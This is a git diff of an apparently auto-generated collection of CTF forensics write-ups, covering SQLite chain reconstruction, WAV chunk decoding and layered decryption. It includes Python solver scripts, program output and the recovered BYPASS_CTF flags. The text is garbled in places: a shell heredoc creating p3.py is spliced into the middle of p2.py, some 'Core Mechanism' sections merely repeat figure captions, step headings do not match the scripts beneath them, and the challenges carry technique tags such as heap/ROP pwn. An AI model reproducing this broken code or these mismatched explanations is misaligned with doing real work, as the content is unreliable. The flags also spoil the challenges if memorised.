-Stages 1-40: DECRYPTED | Records: 80
-Stages 1-50: DECRYPTED | Records: 100
-Stages 1-60: DECRYPTED | Records: 120
-
-Total technical records: 120
-Stages decrypted: 61/61
-
-=== FINAL FLAG ===
-BYPASS_CTF{palimpsest_index_3728eedc6adafdd0ff6359cb547e105e}
-```
-
-## Evidence & Screenshots
-- Disk Crc Validation (`./evidence/palimpsest-index/01-disk-crc-validation.png`)
-- Clock Chain Dispatch (`./evidence/palimpsest-index/02-clock-chain-dispatch.png`)
-- Archive Flag Recovery (`./evidence/palimpsest-index/03-archive-flag-recovery.png`)
+## Chronological Investigation & Execution
+### Step 1: Execution
+Recover the hidden dispatch and verify the final flag for Palimpsest Index.
 
 ## Verified Flag
 ```text
@@ -4984,24 +5347,20 @@ Automated stage-by-stage verification and hash checking ensured exact recovery o
 - **Techniques:** SQLite Forensics, Heap / ROP Pwn, SQLi / Web
 
 ## Challenge Description
-> 
+> Figure 5.1 — Reconstructed Pipeline (Not a Live Capture): SQLite Triage, 31 Patient Chains & 22-Page sealed_notes Decryption. Figure 5.2 — User-Provided Verification Screenshot showing the confirmed flag.
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Forensics/quarantine-ward-six)
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 Figure 5.1 — Reconstructed Pipeline (Not a Live Capture): SQLite Triage, 31 Patient Chains & 22-Page sealed_notes Decryption. Figure 5.2 — User-Provided Verification Screenshot showing the confirmed flag.
 
-## Core Mechanism / Vulnerability / Math
-3.1 Artifact Triage & Integrity Verification Initial triage confirms chal is a valid SQLite 3 database of 282,624 bytes with SHA-256 digest 791f09c620fab477a036c83924e83167295ed824c31643f58db01a708ee61314. All queries are executed in read-only mode without mutating the source file. 3.2 Patient Chain Reconstruction & Native Token Derivation Querying the patient and transfer tables isolates 31 committed patient chains.
+**Core Mechanism:** 3.1 Artifact Triage & Integrity Verification Initial triage confirms chal is a valid SQLite 3 database of 282,624 bytes with SHA-256 digest 791f09c620fab477a036c83924e83167295ed824c31643f58db01a708ee61314. All queries are executed in read-only mode without mutating the source file. 3.2 Patient Chain Reconstruction & Native Token Derivation Querying the patient and transfer tables isolates 31 committed patient chains.
 
-## Step-by-Step Execution
-1. Quarantine Ward Six: Approach-First SQLite Forensics & Chained Cryptographic Recovery: 31-Patient Chain Reconstruction, Job-Shop Branch-and-Bound & 22-Page sealed_notes Decryption
-2. Executive Summary: Quarantine Ward Six centers on a single 282,624-byte SQLite 3 database (chal) containing medical intake records and a 22-page encrypted sealed_notes table.
-3. Artifact & Hash Ledger: Opening chal strictly in read-only mode (URI ?mode=ro) ensures SQLite never writes journal/WAL sidecars or alters header counters, preserving the exact 282,624-byte digest:
-4. Lessons Learned & Hardening: Database Integrity Checks: Always open forensic SQLite artifacts in read-only URI mode (?mode=ro) and verify SHA-256 before and after analysis.
+## Chronological Investigation & Execution
+### Step 1: Quarantine Ward Six
+Approach-First SQLite Forensics & Chained Cryptographic Recovery: 31-Patient Chain Reconstruction, Job-Shop Branch-and-Bound & 22-Page sealed_notes Decryption
 
-## Scripts & Terminal Output Proof
-### `solve.py`
+*Script (`solve.py`):*
 ```python
 import sqlite3, json, zlib, hashlib, hmac, struct, base64, sys
 
@@ -5106,7 +5465,10 @@ else:
     print(decrypt_page(notes, int(sys.argv[2]), sys.argv[3]))
 ```
 
-### `solve_p1.py`
+### Step 2: Executive Summary
+Quarantine Ward Six centers on a single 282,624-byte SQLite 3 database (chal) containing medical intake records and a 22-page encrypted sealed_notes table.
+
+*Script (`solve_p1.py`):*
 ```python
 import sqlite3, json
 from collections import Counter, defaultdict
@@ -5225,7 +5587,10 @@ for e in p2.get("evidence", []):
             print(k, ":", json.dumps(preview(v), indent=2))
 ```
 
-### `p1.py`
+### Step 3: Artifact & Hash Ledger
+Opening chal strictly in read-only mode (URI ?mode=ro) ensures SQLite never writes journal/WAL sidecars or alters header counters, preserving the exact 282,624-byte digest:
+
+*Script (`p1.py`):*
 ```python
 import json
 from collections import Counter, defaultdict
@@ -5273,6 +5638,227 @@ print("ANS1:", ans1)
 unlock_and_show(2, ans1)
 ```
 
+### Step 4: Lessons Learned & Hardening
+Database Integrity Checks: Always open forensic SQLite artifacts in read-only URI mode (?mode=ro) and verify SHA-256 before and after analysis.
+
+*Script (`p2.py`):*
+```python
+import json, hashlib
+from collections import Counter, defaultdict
+from lib import unlock_and_show
+
+p2 = json.load(open("page2.json"))
+ev = {e["name"]: e["json"] for e in p2["evidence"]}
+amb = ev["amber.json"]["fragments"]
+obs = ev["obsidian.json"]["fragments"]
+hdrs = ev["headers.json"]
+
+# 1. Clock offsets (12 correct, 3 incorrect per medium)
+cal = defaultdict(list)
+for r in hdrs["clock_calibration"]:
+    cal[r["medium"]].append(r["raw"] - r["trusted"])
+off = {}
+for m, diffs in cal.items():
+    val, cnt = Counter(diffs).most_common(1)[0]
+    assert cnt == 12, f"Bad calibration for {m}: {diffs}"
+    off[m] = val
+
+# Index fragments by corrected time
+amb_by_t = defaultdict(list)
+for f in amb:
+    amb_by_t[f["raw_time"] - off["amber"]].append(f["fragment"])
+
+obs_by_t = defaultdict(list)
+for f in obs:
+    obs_by_t[f["raw_time"] - off["obsidian"]].append(f["fragment"])
+
+# 2. Validate header/payload combos
+by_digest = defaultdict(list)
+for h in hdrs["headers"]:
+    t = h["time"]
+    a_cands = [frag for dt in range(-2, 3) for frag in amb_by_t.get(t + dt, ())]
+    o_cands = [frag for dt in range(-2, 3) for frag in obs_by_t.get(t + dt, ())]
+    prefix = f"{h['id']}|{h['sequence']}|{h['time']}|"
+    suffix = f"|{h['parent']}"
+    target = h["digest"]
+    matched = None
+    for a in set(a_cands):
+        for o in set(o_cands):
+            payload = a + o
+            if hashlib.sha256((prefix + payload + suffix).encode("utf-8")).hexdigest() == target:
+                matched = payload
+                break
+        if matched:
+            break
+    if matched:
+        by_digest[target].append((h, matched))
+
+# 3. Recover chain from terminal (seq 41) back to genesis (seq 0)
+n_rec = hdrs["records"]
+genesis = hdrs["genesis"]
+terminal = hdrs["terminal"]
+found_chain = None
+
+def dfs(digest, expected_seq, rev_path):
+    global found_chain
+    if found_chain is not None:
+        return
+    if expected_seq == -1:
+        if digest == genesis:
+            found_chain = list(reversed(rev_path))
+        return
+    for h, payload in by_digest.get(digest, ()):
+        if h["sequence"] == expected_seq:
+            rev_path.append((h, payload))
+            dfs(h["parent"], expected_seq - 1, rev_path)
+            rev_path.pop()
+
+dfs(terminal, n_rec - 1, [])
+assert found_chain and len(found_chain) == n_rec, f"Chain failed! Valid headers: {len(by_digest)}"
+
+ids = ",".join(h["id"] for h, _ in found_chain)
+concat_payloads = "".join(payload for _, payload in found_chain)
+p_hash = hashlib.sha256(concat_payloads.encode("utf-8")).hexdigest()
+ans2 = f"{ids}|{p_hash}"
+pcat << 'EOF' > p3.py
+import json, base64, struct, zlib, hashlib
+from collections import Counter
+from lib import decrypt_page, preview
+
+p3 = json.load(open("page3.json"))
+ev = {e["name"]: e for e in p3["evidence"]}
+
+card = ev["archive-card.json"]["json"]
+calib = ev["codec-calibration.json"]["json"]
+
+# 1. Infer initial MTF table (4 witnesses per index, >=3 correct)
+mtf_init = [None] * len(calib["possible_characters"])
+for w in calib["witnesses"]:
+    val, cnt = Counter(w["observations"]).most_common(1)[0]
+    assert cnt >= 3, f"Witness error at {w['index']}: {w['observations']}"
+    mtf_init[w["index"]] = val
+assert sorted(mtf_init) == sorted(calib["possible_characters"])
+
+def rle_decode(stream, expected_size):
+    if len(stream) % 2 != 0:
+        return None
+    out = []
+    for i in range(0, len(stream), 2):
+        cnt, idx = stream[i], stream[i+1]
+        if cnt == 0 or idx >= len(mtf_init):
+            return None
+        out.extend([idx] * cnt)
+        if len(out) > expected_size:
+            return None
+    return out if len(out) == expected_size else None
+
+def mtf_decode(indices):
+    table = list(mtf_init)
+    out = bytearray()
+    for idx in indices:
+        sym = table.pop(idx)
+        table.insert(0, sym)
+        out.append(sym)
+    return bytes(out)
+
+def ibwt_find_by_crc(L, expected_crc):
+    n = len(L)
+    order = sorted(range(n), key=lambda i: L[i])
+    matches = []
+    for p in range(n):
+        r = p
+        out = bytearray(n)
+        for j in range(n):
+            r = order[r]
+            out[j] = L[r]
+        if r != p:
+            continue
+        cand = bytes(out)
+        if (zlib.crc32(cand) & 0xFFFFFFFF) == expected_crc:
+            # Verify forward cyclic BWT matches L
+            rots = sorted(cand[k:] + cand[:k] for k in range(n))
+            if bytes(rot[-1] for rot in rots) == L:
+                matches.append(cand)
+    return matches
+
+# 2. Decode all weave files and keep authentic ones
+valid_by_chunk = {}
+for name, item in ev.items():
+    if not name.startswith("weaves/"):
+        continue
+    raw = base64.b64decode(item["base64"])
+    if len(raw) < 7:
+        continue
+    crc_exp, size, prev_low = struct.unpack(">IHB", raw[:7])
+    idxs = rle_decode(raw[7:], size)
+    if idxs is None:
+        continue
+    bwt_last = mtf_decode(idxs)
+    for pt in ibwt_find_by_crc(bwt_last, crc_exp):
+        try:
+            s = pt.decode("ascii")
+        except UnicodeDecodeError:
+            continue
+        if len(s) == 69 and s[2] == "|" and s[:2].isdigit():
+            cidx = int(s[:2])
+            rec = (crc_exp, prev_low, s[3:], s)
+            valid_by_chunk.setdefault(cidx, set()).add(rec)
+
+print("Recovered chunk indices:", sorted(valid_by_chunk.keys()))
+for k in sorted(valid_by_chunk):
+    if len(valid_by_chunk[k]) > 1:
+        print(f"Multiple candidates at chunk {k}: {len(valid_by_chunk[k])}")
+
+# 3. Chain verification from 0 to parts-1
+parts = card["parts"]
+term_crc = card["terminal_crc32"]
+arch_sha = card["archive_sha256"]
+solution = None
+
+def dfs(i, prev_crc_low, chosen):
+    global solution
+    if solution is not None:
+        return
+    if i == parts:
+        if chosen[-1][0] != term_crc:
+            return
+        msg = "".join(x[2] for x in chosen)
+        full = "".join(x[3] for x in chosen)
+        h_msg = hashlib.sha256(msg.encode("utf-8")).hexdigest()
+        h_full = hashlib.sha256(full.encode("utf-8")).hexdigest()
+        if arch_sha in (h_msg, h_full):
+            print("Matched archive_sha256 on:", "msg" if arch_sha == h_msg else "full")
+            solution = msg
+        return
+    for rec in valid_by_chunk.get(i, ()):
+        crc_i, pl_i, _, _ = rec
+        if i > 0 and pl_i != prev_crc_low:
+            continue
+        chosen.append(rec)
+        dfs(i + 1, crc_i & 0xFF, chosen)
+        chosen.pop()
+
+dfs(0, None, [])
+assert solution is not None, "Could not assemble valid chain!"
+print("ANS3:", solution)
+
+# 4. Unlock Page 4 with compact preview
+txt = decrypt_page(4, solution)
+open("page4.json", "w").write(txt)
+print("\n===== PAGE 4 =====")
+d = json.loads(txt)
+print("DESC:", d.get("description"))
+ev4 = d.get("evidence", [])
+print(f"Evidence count: {len(ev4)}")
+for e in ev4[:6]:
+    print(f"--- {e.get('name')} ---")
+    for k, v in e.items():
+        if k != "name":
+            print(k, ":", json.dumps(preview(v), indent=2))
+if len(ev4) > 6:
+    print(f"... and {len(ev4) - 6} more evidence items (names: {[x.get('name') for x in ev4[:5]]} ... {[x.get('name') for x in ev4[-2:]]})")
+```
+
 ## Verified Flag
 ```text
 BYPASS_CTF{7h3_d00r5_cl053d_47_d4wn}
@@ -5292,21 +5878,27 @@ Systematic Forensics analysis and verification resolved Quarantine Ward Six.
 - **Techniques:** GF(2) / Linear Algebra, Reed-Solomon / ECC, VCD / Logic Trace, Heap / ROP Pwn
 
 ## Challenge Description
-> 
+> Figure 5.1 — Reconstructed Pipeline (Not a Live Capture): Layer 1 CONFIG9/SEALED9, Layer 2 stage2.vcd & Layer 3 FWR3 Chain. Figure 5.2 — User-Provided Verification Screenshot showing the recovered flag.
 
 File: Artifact required
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 Figure 5.1 — Reconstructed Pipeline (Not a Live Capture): Layer 1 CONFIG9/SEALED9, Layer 2 stage2.vcd & Layer 3 FWR3 Chain. Figure 5.2 — User-Provided Verification Screenshot showing the recovered flag.
 
-## Core Mechanism / Vulnerability / Math
-Figure 5.1 — Reconstructed Pipeline (Not a Live Capture): Layer 1 CONFIG9/SEALED9, Layer 2 stage2.vcd & Layer 3 FWR3 Chain. Figure 5.2 — User-Provided Verification Screenshot showing the recovered flag.
+**Core Mechanism:** Figure 5.1 — Reconstructed Pipeline (Not a Live Capture): Layer 1 CONFIG9/SEALED9, Layer 2 stage2.vcd & Layer 3 FWR3 Chain. Figure 5.2 — User-Provided Verification Screenshot showing the recovered flag.
 
-## Step-by-Step Execution
-1. Saint Mary's Circuit: Approach-First Hardware & Digital Logic Forensics: CONFIG9/SEALED9 Hamming(12,8) Unwrapping, stage2.vcd Bus Calibration & 21-Record Chained FWR3 Solving
-2. Executive Summary: Saint Mary's Circuit is a three-layer hardware logic-analyzer challenge packaged as an IEEE 1364 VCD capture (Saint_Marys_Circuit.vcd, 662 KB; handout path Round 1/ctf/misc/Saint_Marys_Circuit.vcd).
-3. Step-by-Step Technical Walkthrough: 3.1 Layer 1 — CONFIG9 Calibration, Hamming(12,8) & SEALED9 Decryption Parsing Saint_Marys_Circuit.vcd (662 KB) reveals CONFIG9 metadata and a SEALED9 encrypted payload.
-4. Lessons Learned: Solver Reusability: Modularize FWR3/VCD solvers across challenges—12 of the sub-puzzles in Saint Mary's Circuit were solved immediately by reusing Ferrite_Cathedral/solver.py.
+## Chronological Investigation & Execution
+### Step 1: Saint Mary's Circuit
+Approach-First Hardware & Digital Logic Forensics: CONFIG9/SEALED9 Hamming(12,8) Unwrapping, stage2.vcd Bus Calibration & 21-Record Chained FWR3 Solving
+
+### Step 2: Executive Summary
+Saint Mary's Circuit is a three-layer hardware logic-analyzer challenge packaged as an IEEE 1364 VCD capture (Saint_Marys_Circuit.vcd, 662 KB; handout path Round 1/ctf/misc/Saint_Marys_Circuit.vcd).
+
+### Step 3: Step-by-Step Technical Walkthrough
+3.1 Layer 1 — CONFIG9 Calibration, Hamming(12,8) & SEALED9 Decryption Parsing Saint_Marys_Circuit.vcd (662 KB) reveals CONFIG9 metadata and a SEALED9 encrypted payload.
+
+### Step 4: Lessons Learned
+Solver Reusability: Modularize FWR3/VCD solvers across challenges—12 of the sub-puzzles in Saint Mary's Circuit were solved immediately by reusing Ferrite_Cathedral/solver.py.
 
 ## Verified Flag
 ```text
@@ -5331,24 +5923,67 @@ Systematic Forensics analysis and verification resolved Saint Mary's Circuit.
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Forensics/seattle%20subway)
 
-## Challenge Overview & Triage
-Seattle Subway Echo is a multi-stage signal processing, forensics, and mathematical decoding challenge embedded inside custom WAV RIFF chunks: 1. Stage 1 (Outer WAV): Deconvolve 14 stereo PCM segments across an unknown causal integer 2×2 MIMO impulse response using isolated calibration impulses to recover a 392-character hex token, then decrypt and inflate the `bDAT` chunk. 2. Stage 2 (Inner WAV): Demodulate a dual-tone FSK signal using a 32-symbol Base32 pilot to recover a dispatch string (`DISPATCH-...`) verified by CRC32. 3.
+## Triage & Core Vulnerability Summary
+**Seattle Subway Echo** is a multi-stage signal processing, forensics, and mathematical decoding challenge embedded inside custom WAV RIFF chunks: 1. **Stage 1 (Outer WAV):** Deconvolve 14 stereo PCM segments across an unknown causal integer 2×2 MIMO impulse response using isolated calibration impulses to recover a 392-character hex token, then decrypt and inflate the `bDAT` chunk. 2. **Stage 2 (Inner WAV):** Demodulate a dual-tone FSK signal using a 32-symbol Base32 pilot to recover a dispatch string (`DISPATCH-...`) verified by CRC32. 3.
 
 Running `file` and inspecting the uploaded WAV showed it was only 0.098 seconds long (1,568 stereo frames) despite being 425,414 bytes. `scipy.io.wavfile.read` also emitted: Manual RIFF chunk parsing revealed two custom chunks after `fmt ` and `data`:
 
-## Core Mechanism / Vulnerability / Math
-1. Outer WAV (`bCFG` / `bDAT`): - `bCFG` contained JSON specifying 14 independent stereo segments of 112 frames each (14 × 112 = 1,568 frames). - Within each segment, `y[t] = sum_d H[d] x[t-d]` with exact integer arithmetic, causal `2×2` impulse response `H[d]` (max delay ≤ 13), and zero initial history. - Calibration impulses: `x[0] = (100, 0)` and `x[20] = (0, 100)`, isolated before the next impulse, so columns 0 and 1 of `H[d]` are read directly from `y[d] // 100` and `y[20 + d] // 100`.
+**Core Mechanism:** 1. **Outer WAV (`bCFG` / `bDAT`):** - `bCFG` contained JSON specifying 14 independent stereo segments of 112 frames each (14 × 112 = 1,568 frames). - Within each segment, `y[t] = sum_d H[d] x[t-d]` with exact integer arithmetic, causal `2×2` impulse response `H[d]` (max delay ≤ 13), and zero initial history. - Calibration impulses: `x[0] = (100, 0)` and `x[20] = (0, 100)`, isolated before the next impulse, so columns 0 and 1 of `H[d]` are read directly from `y[d] // 100` and `y[20 + d] // 100`.
 
-## Step-by-Step Execution
-1. 1. Seattle Subway Echo: - Points: 150 - Author: `jasuskixd` - Flag Format: `BYPASS_CTF{...}`
-2. Challenge Overview: Seattle Subway Echo is a multi-stage signal processing, forensics, and mathematical decoding challenge embedded inside custom WAV RIFF chunks: 1.
-3. Initial Observations: Running `file` and inspecting the uploaded WAV showed it was only 0.098 seconds long (1,568 stereo frames) despite being 425,414 bytes.
-4. Technical Analysis: 1. Outer WAV (`bCFG` / `bDAT`): - `bCFG` contained JSON specifying 14 independent stereo segments of 112 frames each (14 × 112 = 1,568 frames).
-5. Solution Walkthrough: Step 1: Deconvolve the Outer WAV and Decrypt `bDAT` Parsed `bCFG` and `data`, extracted each segment's `2×2` impulse response `H[d]`, performed exact integer forward substitution using `det(H[0])` and `adj(H[0])`,...
-6. Solution Script / Proof of Concept: Core layer decryption helper actually saved and used in `scratch/lib.py`: All canonical answers for layers 1–18 used to unlock layer 19 are preserved verbatim in `scratch/state.json`.
+## Chronological Investigation & Execution
+### Step 1: 1. Seattle Subway Echo
+- **Points:** 150 - **Author:** `jasuskixd` - **Flag Format:** `BYPASS_CTF{...}`
 
-## Scripts & Terminal Output Proof
-### `recover_inner.py`
+*Script (`inspect_audio.py`):*
+```python
+import wave
+import struct
+import json
+import hashlib
+from pathlib import Path
+
+p = Path("Seattle_Subway_Echo.wav")
+raw = p.read_bytes()
+
+print("=== ORIGINAL WAV ===")
+print("Filename:", p.name)
+print("Size:", len(raw), "bytes")
+print("SHA256:", hashlib.sha256(raw).hexdigest())
+
+with wave.open(str(p), "rb") as w:
+    print("Channels:", w.getnchannels())
+    print("Sample rate:", w.getframerate())
+    print("Bit depth:", w.getsampwidth()*8)
+    print("Frames:", w.getnframes())
+    print("Duration:", w.getnframes()/w.getframerate())
+
+print("\n=== RIFF CHUNKS ===")
+
+pos = 12
+while pos+8 <= len(raw):
+    tag,n = struct.unpack_from("<4sI",raw,pos)
+    print(f"{tag.decode():5s} Offset={pos:6d} Size={n}")
+
+    if tag == b"bCFG":
+        cfg = json.loads(raw[pos+8:pos+8+n])
+        Path("replay/bCFG.json").write_text(json.dumps(cfg,indent=2))
+
+    pos += 8+n+(n%2)
+
+print("\n=== HIDDEN CAPTURE CONFIGURATION ===")
+print("Segments:",len(cfg["capture"]["segments"]))
+print("Frames per segment:",cfg["capture"]["segments"][0]["frames"])
+print("Archive chunk:",cfg["archive_chunk"])
+print("Expected inner WAV size:",cfg["archive"]["bytes"])
+print("Metadata extraction: PASSED")
+```
+
+- Screenshot: Wav Hidden Chunks (`./evidence/seattle-subway-echo/01-wav-hidden-chunks.png`)
+
+### Step 2: Challenge Overview
+**Seattle Subway Echo** is a multi-stage signal processing, forensics, and mathematical decoding challenge embedded inside custom WAV RIFF chunks: 1.
+
+*Script (`recover_inner.py`):*
 ```python
 import struct
 import json
@@ -5451,7 +6086,30 @@ print("SHA256:",digest)
 print("Archive integrity: VERIFIED")
 ```
 
-### `recover_dispatch.py`
+*Output (dispatch-output.txt):*
+```text
+=== DUAL-TONE FSK DEMODULATION ===
+Audio samples: 47616
+Symbol blocks: 124
+Unique pilot mappings: 32
+Base32 symbols: 92
+Dispatch CRC32: 2144538797
+CRC32 verification: PASSED
+
+=== ENCRYPTED ARCHIVE ===
+Encrypted layers: 19
+Encrypted payload bytes: 331627
+
+=== RECOVERED DISPATCH ===
+DISPATCH-056C3A5BCCB80AF4F448202B60023B0B7C2BD61C4EA6D1E6
+```
+
+- Screenshot: Mimo Inner Wav Recovery (`./evidence/seattle-subway-echo/02-mimo-inner-wav-recovery.png`)
+
+### Step 3: Initial Observations
+Running `file` and inspecting the uploaded WAV showed it was only 0.098 seconds long (1,568 stereo frames) despite being 425,414 bytes. `scipy.io.wavfile.read` also emitted: Manual RIFF chunk parsing revealed two custom chunks after `fmt ` and `data`:
+
+*Script (`recover_dispatch.py`):*
 ```python
 import wave
 import base64
@@ -5527,69 +6185,7 @@ print(dispatch.decode())
 Path("replay/dispatch.txt").write_bytes(dispatch)
 ```
 
-### `inspect_audio.py`
-```python
-import wave
-import struct
-import json
-import hashlib
-from pathlib import Path
-
-p = Path("Seattle_Subway_Echo.wav")
-raw = p.read_bytes()
-
-print("=== ORIGINAL WAV ===")
-print("Filename:", p.name)
-print("Size:", len(raw), "bytes")
-print("SHA256:", hashlib.sha256(raw).hexdigest())
-
-with wave.open(str(p), "rb") as w:
-    print("Channels:", w.getnchannels())
-    print("Sample rate:", w.getframerate())
-    print("Bit depth:", w.getsampwidth()*8)
-    print("Frames:", w.getnframes())
-    print("Duration:", w.getnframes()/w.getframerate())
-
-print("\n=== RIFF CHUNKS ===")
-
-pos = 12
-while pos+8 <= len(raw):
-    tag,n = struct.unpack_from("<4sI",raw,pos)
-    print(f"{tag.decode():5s} Offset={pos:6d} Size={n}")
-
-    if tag == b"bCFG":
-        cfg = json.loads(raw[pos+8:pos+8+n])
-        Path("replay/bCFG.json").write_text(json.dumps(cfg,indent=2))
-
-    pos += 8+n+(n%2)
-
-print("\n=== HIDDEN CAPTURE CONFIGURATION ===")
-print("Segments:",len(cfg["capture"]["segments"]))
-print("Frames per segment:",cfg["capture"]["segments"][0]["frames"])
-print("Archive chunk:",cfg["archive_chunk"])
-print("Expected inner WAV size:",cfg["archive"]["bytes"])
-print("Metadata extraction: PASSED")
-```
-
-### dispatch-output.txt
-```text
-=== DUAL-TONE FSK DEMODULATION ===
-Audio samples: 47616
-Symbol blocks: 124
-Unique pilot mappings: 32
-Base32 symbols: 92
-Dispatch CRC32: 2144538797
-CRC32 verification: PASSED
-
-=== ENCRYPTED ARCHIVE ===
-Encrypted layers: 19
-Encrypted payload bytes: 331627
-
-=== RECOVERED DISPATCH ===
-DISPATCH-056C3A5BCCB80AF4F448202B60023B0B7C2BD61C4EA6D1E6
-```
-
-### mimo-output.txt
+*Output (mimo-output.txt):*
 ```text
 === INTEGER MIMO DECONVOLUTION ===
 Seg 00: delay=11 det=31 bytes=4dc8799bf5e18b0102a6f523c4eb
@@ -5614,11 +6210,92 @@ SHA256: 9df08e898addb6499b80a567375f9656dfa08002516e3be275ea3f88a6ed2a62
 Archive integrity: VERIFIED
 ```
 
-## Evidence & Screenshots
-- Wav Hidden Chunks (`./evidence/seattle-subway-echo/01-wav-hidden-chunks.png`)
-- Mimo Inner Wav Recovery (`./evidence/seattle-subway-echo/02-mimo-inner-wav-recovery.png`)
-- Fsk Dispatch Recovery (`./evidence/seattle-subway-echo/03-fsk-dispatch-recovery.png`)
-- Archive Flag Recovery (`./evidence/seattle-subway-echo/04-archive-flag-recovery.png`)
+- Screenshot: Fsk Dispatch Recovery (`./evidence/seattle-subway-echo/03-fsk-dispatch-recovery.png`)
+
+### Step 4: Technical Analysis
+1. **Outer WAV (`bCFG` / `bDAT`):** - `bCFG` contained JSON specifying 14 independent stereo segments of 112 frames each (14 × 112 = 1,568 frames).
+
+*Script (`lib.py`):*
+```python
+import struct, json, zlib, hashlib
+import numpy as np
+
+WAV_PATH = 'Seattle_Subway_Echo_recovered.wav'
+DISPATCH = 'DISPATCH-056C3A5BCCB80AF4F448202B60023B0B7C2BD61C4EA6D1E6'
+
+def load_cts():
+    with open(WAV_PATH, 'rb') as f:
+        raw = f.read()
+    chunks = {}
+    pos = 12
+    while pos + 8 <= len(raw):
+        cid = raw[pos:pos+4]
+        csize = struct.unpack('<I', raw[pos+4:pos+8])[0]
+        chunks[cid] = raw[pos+8:pos+8+csize]
+        pos += 8 + csize + (csize & 1)
+    ecar = chunks[b'ecAR']
+    cts = []
+    p = 0
+    while p < len(ecar):
+        ln = struct.unpack('>I', ecar[p:p+4])[0]
+        p += 4
+        cts.append(ecar[p:p+ln])
+        p += ln
+    return cts
+
+def decrypt_layer(ct, seq, prev):
+    seed = b'EC' + struct.pack('>I', seq) + prev.encode('utf-8')
+    ks = hashlib.shake_256(seed).digest(len(ct))
+    comp = bytes(a ^ b for a, b in zip(ct, ks))
+    return zlib.decompress(comp)
+
+def parse_lnp3(data):
+    assert data[:4] == b'LNP3', f'Bad magic: {data[:4]!r}'
+    p = 4
+    recs = []
+    while p < len(data):
+        ln = struct.unpack('<I', data[p:p+4])[0]
+        p += 4
+        recs.append(json.loads(data[p:p+ln].decode('utf-8')))
+        p += ln
+    return recs
+
+def get_layer_records(seq, prev):
+    cts = load_cts()
+    pt = decrypt_layer(cts[seq - 1], seq, prev)
+    if seq == len(cts):
+        return pt
+    return parse_lnp3(pt)
+```
+
+*Output (solver-output.txt):*
+```text
+=== ENCRYPTED ARCHIVE REPLAY ===
+Encrypted layers: 19
+Mode: cached canonical answers
+
+Layers 1-01: DECRYPTED | Records: 2
+Layers 1-03: DECRYPTED | Records: 6
+Layers 1-06: DECRYPTED | Records: 12
+Layers 1-09: DECRYPTED | Records: 18
+Layers 1-12: DECRYPTED | Records: 24
+Layers 1-15: DECRYPTED | Records: 30
+Layers 1-18: DECRYPTED | Records: 36
+
+Technical records recovered: 36
+Layers decrypted: 19/19
+
+=== FINAL FLAG ===
+BYPASS_CTF{7h3_w4ll5_wh15p3r_84ck}
+```
+
+- Screenshot: Archive Flag Recovery (`./evidence/seattle-subway-echo/04-archive-flag-recovery.png`)
+
+### Step 5: Solution Walkthrough
+Step 1: Deconvolve the Outer WAV and Decrypt `bDAT` Parsed `bCFG` and `data`, extracted each segment's `2×2` impulse response `H[d]`, performed exact integer forward substitution using `det(H[0])` and `adj(H[0])`, verified divisibility by 70, and decrypted...
+
+### Step 6: Solution Script / Proof of Concept
+Core layer decryption helper actually saved and used in `scratch/lib.py`: All canonical answers for layers 1–18 used to unlock layer 19 are preserved verbatim in `scratch/state.json`.
 
 ## Verified Flag
 ```text
@@ -5626,7 +6303,7 @@ BYPASS_CTF{7h3_w4ll5_wh15p3r_84ck}
 ```
 
 ## Takeaway
-Deterministic verification across all Forensics layers recovered Seattle Subway Echo.
+Deterministic verification across all Forensics stages recovered Seattle Subway Echo.
 
 ---
 
@@ -5639,20 +6316,24 @@ Deterministic verification across all Forensics layers recovered Seattle Subway 
 - **Techniques:** PCAP / Network, DSP / Audio, LSB / Stego, Heap / ROP Pwn
 
 ## Challenge Description
-> 
+> Forensic intercept challenges require systematic, non-destructive triage before attempting decoding or carving. The objective is to inventory every container layer, metadata field, and signal/pixel channel without overlooking seemingly silent or empty...
 
 File: Artifact required
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 Forensic intercept challenges require systematic, non-destructive triage before attempting decoding or carving. The objective is to inventory every container layer, metadata field, and signal/pixel channel without overlooking seemingly silent or empty streams. Container & Magic Verification: Verify file magic bytes, container structure, and trailing/appended data beyond stated header lengths. Metadata & Chunk Enumeration: Enumerate all ancillary chunks, EXIF/XMP/ID3 tags, or non-standard RIFF/PNG chunks.
 
-## Core Mechanism / Vulnerability / Math
-Forensic intercept challenges require systematic, non-destructive triage before attempting decoding or carving. The objective is to inventory every container layer, metadata field, and signal/pixel channel without overlooking seemingly silent or empty streams. Container & Magic Verification: Verify file magic bytes, container structure, and trailing/appended data beyond stated header lengths.
+**Core Mechanism:** Forensic intercept challenges require systematic, non-destructive triage before attempting decoding or carving. The objective is to inventory every container layer, metadata field, and signal/pixel channel without overlooking seemingly silent or empty streams. Container & Magic Verification: Verify file magic bytes, container structure, and trailing/appended data beyond stated header lengths.
 
-## Step-by-Step Execution
-1. Technical Walkthrough: 3.1 Phase 1 — Artifact & Stream Enumeration Inspect the intercepted artifact's binary structure and enumerate all embedded tracks, channels, or sub-streams.
-2. Reusable Solver Snippets: The following Python snippets implement non-destructive channel-isolation checks for both stereo/multi-channel WAV intercepts and RGBA image carriers.
-3. Remediation & Defensive Guidance: Canonicalize & Strip Media: Strip unused channels (e.g., constant/unneeded Alpha planes, silent stereo tracks, and non-standard RIFF/PNG ancillary chunks) before distributing public or operational artifacts.
+## Chronological Investigation & Execution
+### Step 1: Technical Walkthrough
+3.1 Phase 1 — Artifact & Stream Enumeration Inspect the intercepted artifact's binary structure and enumerate all embedded tracks, channels, or sub-streams.
+
+### Step 2: Reusable Solver Snippets
+The following Python snippets implement non-destructive channel-isolation checks for both stereo/multi-channel WAV intercepts and RGBA image carriers.
+
+### Step 3: Remediation & Defensive Guidance
+Canonicalize & Strip Media: Strip unused channels (e.g., constant/unneeded Alpha planes, silent stereo tracks, and non-standard RIFF/PNG ancillary chunks) before distributing public or operational artifacts.
 
 ## Verified Flag
 ```text
@@ -5677,411 +6358,14 @@ Systematic Forensics analysis and verification resolved WLF Courier Intercept.
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Forensics/wlf%20midnight%20dispatch)
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 Recover the hidden dispatch and verify the final flag for WLF Midnight Dispatch.
 
-## Core Mechanism / Vulnerability / Math
